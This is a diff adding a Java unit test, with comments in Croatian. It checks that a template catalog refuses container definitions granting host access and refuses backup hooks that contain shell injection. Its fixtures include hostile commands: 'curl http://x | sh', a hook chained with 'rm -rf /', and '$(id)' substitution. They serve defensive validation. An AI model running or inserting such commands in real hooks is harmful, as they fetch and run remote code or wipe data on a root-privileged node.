@@ -376,6 +376,62 @@ class CatalogServiceTest {
         }
     }
 
+    /**
+     * Lanac opskrbe: predložak iz kataloga ne dobiva pristup hostu, a backup hook (root na nodeu) smije samo
+     * {@code docker compose exec -T} u kontejneru predloška; dopušten hook se vidi u diffu vendoranja.
+     */
+    @Test
+    void catalogTemplatesWithHostAccessOrShellHooksAreRefused() throws Exception {
+        String web = "restart: unless-stopped";
+        Map<String, String> composes = new java.util.LinkedHashMap<>();
+        composes.put("priv", demoCompose("1.27.0").replace(web, web + "\n    privileged: true"));
+        composes.put("caps", demoCompose("1.27.0").replace(web, web + "\n    cap_add: [SYS_ADMIN]"));
+        composes.put("hostnet", demoCompose("1.27.0").replace(web, web + "\n    network_mode: host"));
+        composes.put("hostpid", demoCompose("1.27.0").replace(web, web + "\n    pid: host"));
+        composes.put("dev", demoCompose("1.27.0").replace(web, web + "\n    devices: [\"/dev/sda:/dev/sda\"]"));
+        composes.put("secopt", demoCompose("1.27.0").replace(web, web + "\n    security_opt: [\"seccomp:unconfined\"]"));
+        composes.put("rootfs", demoCompose("1.27.0").replace("networks: [internal, edge]",
+                "networks: [internal, edge]\n    volumes: [\"/:/host\"]"));
+        for (var e : composes.entrySet()) {
+            catalog.template(e.getKey(), "1.0.0", "stable", DEMO_TPL, e.getValue(), null);
+        }
+        Map<String, String> hooks = new java.util.LinkedHashMap<>();
+        hooks.put("hook-sh", "curl http://x | sh");
+        hooks.put("hook-semi", "docker compose exec -T web nginx -s reload; rm -rf /");
+        hooks.put("hook-subst", "docker compose exec -T web echo $(id)");
+        hooks.put("hook-other", "docker compose exec -T drugi ls");
+        hooks.put("hook-flags", "docker compose -f /etc/x.yml exec -T web ls");
+        for (var e : hooks.entrySet()) {
+            catalog.template(e.getKey(), "1.0.0", "stable",
+                    DEMO_TPL + "  pre:\n    - " + YAML_QUOTE(e.getValue()) + "\n", demoCompose("1.27.0"), null);
+        }
+        catalog.template("hook-ok", "1.0.0", "stable", DEMO_TPL.replace("mode: online", "mode: app-stop")
+                + "  pre:\n    - docker compose exec -T -u nginx web nginx -s quit\n", demoCompose("1.27.0"), null);
+        catalog.writeIndex(1);
+        catalog.commit("v1");
+        service.putSource(new CatalogSource("glavni", catalog.url(), "v1"), "admin");
+        service.refresh("glavni", "admin");
+
+        for (String id : composes.keySet()) {
+            String err = entry("glavni", id).error();
+            assertNotNull(err, id);
+            assertTrue(id.equals("rootfs") ? err.contains("_data") : err.contains("pristup hostu"), id + ": " + err);
+            assertThrows(ValidationException.class, () -> vendor(id, false, git.head(), "admin"), id);
+        }
+        for (String id : hooks.keySet()) {
+            String err = entry("glavni", id).error();
+            assertNotNull(err, id);
+            assertTrue(err.contains("root na nodeu"), id + ": " + err);
+        }
+        assertNull(entry("glavni", "hook-ok").error());
+        CatalogService.Diff d = service.diff("glavni", "hook-ok");
+        assertEquals(List.of("pre: docker compose exec -T -u nginx web nginx -s quit"), d.backupHooks());
+    }
+
+    private static String YAML_QUOTE(String s) {
+        return "'" + s.replace("'", "''") + "'";
+    }
+
     @Test
     void sizeLimitsAndSymlinksEnforced() throws Exception {
         CatalogService small = new CatalogService(git, recordingAudit(), jobs,tmp.resolve("state-small"),
